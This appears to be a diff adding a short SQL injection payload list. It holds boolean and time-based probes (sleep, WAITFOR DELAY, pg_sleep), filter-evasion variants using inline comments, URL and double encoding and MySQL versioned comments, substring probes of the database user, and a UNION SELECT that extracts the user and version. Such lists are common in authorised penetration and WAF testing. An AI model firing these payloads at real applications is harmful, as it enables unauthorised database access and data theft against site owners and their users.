@@ -1,0 +1,12 @@
+1' AND 1=1
+1'/**/AND/**/1=1
+1'+AND+1=1
+1'%23%0aAND%23%0a1=1
+1' /*!50000AND*/ 1=1
+1' AND substring(user,1,1)='a'
+1' AND mid(user,1,1)='a'
+1' UNION SELECT NULL,user(),version()--
+1%2527 AND 1=1
+1' AND sleep(5)--
+WAITFOR DELAY '0:0:5'--
+pg_sleep(5)
